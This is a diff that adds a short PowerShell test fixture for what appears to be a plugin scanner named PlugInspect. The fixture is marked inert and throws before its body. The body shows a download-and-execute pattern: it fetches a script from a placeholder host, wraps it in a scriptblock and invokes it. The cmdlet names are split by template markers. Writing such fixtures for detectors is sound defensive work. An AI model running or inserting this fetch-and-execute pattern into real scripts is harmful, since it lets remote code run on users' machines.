@@ -1,0 +1,8 @@
+# PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+throw 'PlugInspect test fixture: not meant to run'
+
+# A download turned into a script block and invoked.
+$client = New-Object Net.{{pi:Web|Client}}
+$text = $client.{{pi:Download|String}}('https://files.example/i.ps1')
+$block = [scriptblock]::Create($text)
+& $block
